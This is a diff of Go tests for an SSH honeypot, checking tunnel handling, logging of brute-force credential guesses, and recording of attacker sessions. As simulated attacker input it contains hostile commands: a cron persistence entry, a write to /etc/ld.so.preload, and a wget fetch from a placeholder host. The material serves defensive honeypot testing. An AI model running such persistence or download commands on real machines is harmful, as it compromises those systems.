@@ -2,6 +2,7 @@ package ssh
 
 import (
 	"bytes"
+	"context"
 	"crypto/ed25519"
 	"encoding/binary"
 	"encoding/json"
@@ -9,6 +10,7 @@ import (
 	"fmt"
 	"io"
 	"net"
+	"net/netip"
 	"os"
 	"path/filepath"
 	"slices"
@@ -21,10 +23,12 @@ import (
 	"github.com/the-it-dept/honeypot/internal/access"
 	_ "github.com/the-it-dept/honeypot/internal/cmds/sys" // for the commands that show the machine
 	"github.com/the-it-dept/honeypot/internal/event"
+	"github.com/the-it-dept/honeypot/internal/names"
 	"github.com/the-it-dept/honeypot/internal/record"
 	"github.com/the-it-dept/honeypot/internal/svc"
 	"github.com/the-it-dept/honeypot/internal/testkit"
 	"github.com/the-it-dept/honeypot/internal/testkit/raced"
+	"github.com/the-it-dept/honeypot/internal/world"
 )
 
 // serve starts the service and returns the client's end of a connection to it.
@@ -317,7 +321,7 @@ func until(t *testing.T, r io.Reader, want string) string {
 func TestSignal(t *testing.T) {
 	c, _, done := serve(t, deps(t), nil)
 	defer done()
-	s, err := dial(t, c, "root").NewSession()
+	s, err := dial(t, c, "ubuntu").NewSession() // sshd passes none on to root's programs
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -381,69 +385,186 @@ func TestHostKeyProof(t *testing.T) {
 	if n != 3 {
 		t.Errorf("%d keys", n)
 	}
-	for _, bad := range [][]byte{nil, {0, 0, 0, 9}, appendString(nil, "x")} {
+	if ok, sigs, _ := cc.SendRequest("hostkeys-prove-00@openssh.com", true, nil); !ok || len(sigs) > 0 { // as OpenSSH has it
+		t.Errorf("no keys: %v %x", ok, sigs)
+	}
+	for _, bad := range [][]byte{{0, 0, 0, 9}, appendString(nil, "x")} {
 		if ok, _, _ := cc.SendRequest("hostkeys-prove-00@openssh.com", true, bad); ok {
 			t.Errorf("%x was signed", bad)
 		}
 	}
 }
 
+// TestTunnels follows tunnels to where they lead: a service of this machine, by any of its names, or nowhere.
 func TestTunnels(t *testing.T) {
 	d := deps(t)
-	c, log, done := serve(t, d, nil)
+	seen := &event.Memory{}
+	d.Bus = event.NewBus("test", seen)
+	c, end := join(t, d)
 	cl := dial(t, c, "root")
-	ip := d.Machine.PublicIP.String()
 
-	proxied := func(target, request string) string {
+	through := func(target, say string) string {
 		t.Helper()
 		n, err := cl.Dial("tcp", target)
 		if err != nil {
-			t.Fatal(err)
+			return err.Error()
 		}
 		defer n.Close()
-		_, _ = io.WriteString(n, request)
+		_, _ = io.WriteString(n, say)
 		b, _ := io.ReadAll(n)
 		return string(b)
 	}
-	if got := proxied("api.ipify.org:80", "GET / HTTP/1.1\r\nHost: api.ipify.org\r\n\r\n"); !strings.HasPrefix(got, "HTTP/1.1 200 OK\r\n") || !strings.HasSuffix(got, "\r\n\r\n"+ip) {
-		t.Errorf("%q", got)
+	for _, host := range []string{"127.0.0.1", "localhost", d.Machine.Hostname, d.Machine.PrivateIP.String(), "127.0.0.53"} {
+		if got := through(host+":22", "hello\r\n"); got != "SSH-2.0-"+world.OpenSSH(d.Machine)+"\r\nInvalid SSH identification string.\r\n" {
+			t.Errorf("%s: %q", host, got)
+		}
 	}
-	start := time.Now()
-	if got := proxied("192.0.2.1:25", "EHLO spam.example.com\r\nMAIL FROM:<a@example.com>\r\n"); got != "" {
-		t.Errorf("%q", got)
+	const refused, lost, unknown = "ssh: rejected: connect failed (\"Connection refused\")", "ssh: rejected: connect failed (\"No route to host\")", "ssh: rejected: connect failed (\"Name or service not known\")"
+	for target, want := range map[string]string{"127.0.0.1:9": refused, "localhost:9": refused, d.Machine.PrivateIP.String() + ":9": refused, "192.168.77.1:25": lost, "nosuch.invalid:80": unknown} {
+		start := time.Now()
+		if got := through(target, "EHLO x\r\n"); got != want {
+			t.Errorf("%s: %q", target, got)
+		}
+		if took := time.Since(start); want == refused && took > raced.Limit(time.Second) || want == lost && took < 2*time.Second {
+			t.Errorf("%s took %v", target, took)
+		}
 	}
-	if took := time.Since(start); took < time.Second || took > raced.Limit(8*time.Second) {
-		t.Errorf("an unreachable host took %v", took)
-	}
-	if got := proxied("192.0.2.2:9", strings.Repeat("x", 100_000)); got != "" {
-		t.Errorf("%q", got)
-	}
-	if ok, reply, err := cl.SendRequest("tcpip-forward", true, gossh.Marshal(struct {
-		H string
-		P uint32
-	}{"0.0.0.0", 0})); !ok || err != nil || len(reply) != 4 || binary.BigEndian.Uint32(reply) < 1024 {
-		t.Errorf("%v %x %v", ok, reply, err)
-	}
-	if ok, _, _ := cl.SendRequest("tcpip-forward", true, []byte{1}); ok {
-		t.Error("nonsense was agreed to")
-	}
-	if _, _, err := cl.OpenChannel("direct-tcpip", []byte{0xff, 0xff, 0xff, 0xff}); err == nil {
-		t.Error("a channel to nowhere opened")
-	}
-	if ch, _, err := cl.OpenChannel("direct-streamlocal@openssh.com", append(appendString(nil, "/var/run/docker.sock"), 0, 0, 0, 0, 0, 0, 0, 0)); err == nil {
+	if ch, _, err := cl.OpenChannel("direct-streamlocal@openssh.com", append(appendString(nil, "/var/run/none.sock"), 0, 0, 0, 0, 0, 0, 0, 0)); err == nil {
 		_ = ch.Close()
+		t.Error("a socket that there is not opened")
+	}
+	listen := func(name, host string, port uint32) (bool, []byte) {
+		t.Helper()
+		ok, reply, err := cl.SendRequest(name, true, gossh.Marshal(struct {
+			H string
+			P uint32
+		}{host, port}))
+		if err != nil {
+			t.Error(err)
+		}
+		return ok, reply
+	}
+	if ok, reply := listen("tcpip-forward", "0.0.0.0", 0); !ok || len(reply) != 4 || binary.BigEndian.Uint32(reply) < 1024 {
+		t.Errorf("%v %x", ok, reply)
+	} else if ok, _ = listen("cancel-tcpip-forward", "0.0.0.0", binary.BigEndian.Uint32(reply)); !ok {
+		t.Error("it is not listening")
+	}
+	if ok, _ := listen("tcpip-forward", "localhost", 4000); !ok {
+		t.Error("a free port was not given")
+	}
+	if ok, _ := listen("tcpip-forward", "127.0.0.1", 4000); ok {
+		t.Error("a port was given twice")
+	}
+	short := names.SynAfter
+	names.SynAfter = 2 * time.Minute
+	defer func() { names.SynAfter = short }()
+	go func() { _, _ = cl.Dial("tcp", "192.0.2.1:25") }()
+	time.Sleep(200 * time.Millisecond)
+	_ = cl.Close()
+	end()
+	d.Bus.Close()
+	forwards := seen.Events(event.Forward)
+	for target, want := range map[string]string{"127.0.0.1:22": "connected", "localhost:22": "connected", "127.0.0.1:9": "connection refused", "192.168.77.1:25": "no route to host", "192.0.2.1:25": "the client left",
+		"nosuch.invalid:80": "name or service not known", "/var/run/none.sock": "connection refused"} {
+		if !has(forwards, func(e event.Event) bool {
+			return e.Data["target"] == target && e.Data["outcome"] == want && (want != "connected" || e.Data["raw"] == `hello\r\n`)
+		}) {
+			t.Errorf("nothing about %s being %s in %+v", target, want, forwards)
+		}
+	}
+	mine := seen.Events(event.Login)[0].Session
+	if !has(seen.Events(event.ConnOpen), func(e event.Event) bool { return e.Data["from_session"] == mine }) {
+		t.Errorf("no conversation says that it came through a tunnel: %+v", seen.Events(event.ConnOpen))
+	}
+}
+
+// join is serve on the bus of d, where what else is served there can be found.
+func join(t *testing.T, d svc.Deps) (net.Conn, func()) {
+	t.Helper()
+	s, err := New(d)
+	if err != nil {
+		t.Fatal(err)
+	}
+	l, err := net.Listen("tcp", "127.0.0.1:0")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer l.Close()
+	c, err := net.Dial("tcp", l.Addr().String())
+	if err != nil {
+		t.Fatal(err)
+	}
+	there, err := l.Accept()
+	if err != nil {
+		t.Fatal(err)
+	}
+	_ = c.SetDeadline(time.Now().Add(20 * time.Second))
+	sess := svc.NewSession(d.Bus, "ssh", netip.MustParseAddrPort("198.51.100.7:40000"), 22)
+	done := make(chan struct{})
+	go func() {
+		defer close(done)
+		defer there.Close()
+		s.(svc.Service).Serve(context.Background(), svc.NewConn(there, sess, svc.DefaultLimits))
+	}()
+	return c, func() { _ = c.Close(); <-done; sess.End() }
+}
+
+// TestEveryGuessIsRecorded has clients that try several credentials on one connection, as guessers do: paramiko asks for
+// the service again before each.
+func TestEveryGuessIsRecorded(t *testing.T) {
+	d := deps(t)
+	d.Access.Set(netip.MustParseAddr("127.0.0.1"), "root", "the right one")
+	d.Access.AddKey(netip.MustParseAddr("127.0.0.1"), "root", gossh.FingerprintSHA256(oddKey(0).PublicKey()))
+	c, log, done := serve(t, d, nil)
+	defer c.Close()
+	o := newOdd(t, c)
+	o.exchange("")
+	service := msg(5, str("ssh-userauth"))
+	want := map[string]bool{}
+	for i, p := range []string{"b1", "", strings.Repeat("long", 500), "b2"} {
+		want[p] = true
+		o.send(service)
+		o.want(6)
+		if i == 1 {
+			o.send(request("root", "ssh-connection", "keyboard-interactive", str("", "")))
+			if m := o.want(51); !bytes.Contains(m, []byte("publickey,password\x00")) {
+				t.Errorf("%q", m)
+			}
+		}
+		o.send(passwordOf("root", p))
+		o.want(51)
+	}
+	want["old"], want["b3\x00"] = true, true
+	change := request("root", "ssh-connection", "password", []byte{1}, str("old", "new"))
+	c2, log2, end2 := serve(t, d, nil)
+	defer c2.Close()
+	o2 := newOdd(t, c2)
+	o2.exchange("").service()
+	o2.send(change)
+	o2.want(51)
+	o2.send(ask("root", oddKey(1)))
+	o2.want(51)
+	o2.send(passwordOf("root", "b3\x00"))
+	if p, ok := o2.next(5 * time.Second); !ok || p != nil {
+		t.Errorf("a password that sshd cannot read was answered with %q", p)
 	}
 	done()
-	l := log.Events(event.Forward)
-	for _, want := range []string{"api.ipify.org:80", "192.0.2.1:25", "192.0.2.2:9", "/var/run/docker.sock"} {
-		if !has(l, func(e event.Event) bool { return e.Data["target"] == want }) {
-			t.Errorf("nothing about %s", want)
-		}
-	}
+	end2()
+	l := append(log.Events(event.Login), log2.Events(event.Login)...)
+	key := false
 	for _, e := range l {
-		if raw, _ := e.Data["raw"].(string); e.Data["target"] == "192.0.2.1:25" && !strings.Contains(raw, "MAIL FROM") || e.Size > maxTunnel {
+		if e.Data["accepted"] == true {
 			t.Errorf("%+v", e)
 		}
+		if key = key || e.Key == gossh.FingerprintSHA256(oddKey(1).PublicKey()); e.Key == "" {
+			delete(want, e.Password)
+		}
+		if e.Password == "old" && e.Data["new_password"] != "new" {
+			t.Errorf("%+v", e)
+		}
+	}
+	if len(want) > 0 || !key {
+		t.Errorf("not in the log: %v (the key: %v)", want, key)
 	}
 }
 
@@ -532,5 +653,48 @@ func TestFilesAgreeWithTheServer(t *testing.T) {
 			}
 		}
 		done()
+	}
+}
+
+// TestWhatIsLeftGoesOn: a loader hangs up at once, and its later stages are what is worth seeing.
+func TestWhatIsLeftGoesOn(t *testing.T) {
+	c, log, done := serve(t, deps(t), nil)
+	cl := dial(t, c, "root")
+	one, err := cl.NewSession()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := one.Start("sleep 4; echo '* * * * * /tmp/k' | crontab -"); err != nil {
+		t.Fatal(err)
+	}
+	two, err := cl.NewSession()
+	if err != nil {
+		t.Fatal(err)
+	}
+	in, _ := two.StdinPipe()
+	if err := two.RequestPty("xterm", 24, 80, nil); err != nil {
+		t.Fatal(err)
+	}
+	if err := two.Shell(); err != nil {
+		t.Fatal(err)
+	}
+	_, _ = io.WriteString(in, "sleep 4\necho x > /etc/ld.so.preload\nexit\nwget http://203.0.113.9/late\n")
+	time.Sleep(300 * time.Millisecond)
+	_ = c.Close()
+	var ids []string
+	for end := time.Now().Add(raced.Limit(15 * time.Second)); time.Now().Before(end); time.Sleep(20 * time.Millisecond) {
+		ids = nil
+		for _, e := range append(append(log.Events("persistence.file"), log.Events("persistence.cron")...), log.Events(event.Command)...) {
+			if e.Kind != event.Command || e.Data["ran"] == false {
+				ids = append(ids, e.Session)
+			}
+		}
+		if len(ids) >= 3 {
+			break
+		}
+	}
+	done()
+	if len(ids) != 3 || ids[0] != ids[1] || ids[0] != ids[2] || ids[0] != log.Events(event.Login)[0].Session {
+		t.Errorf("recorded in the sessions %q", ids)
 	}
 }
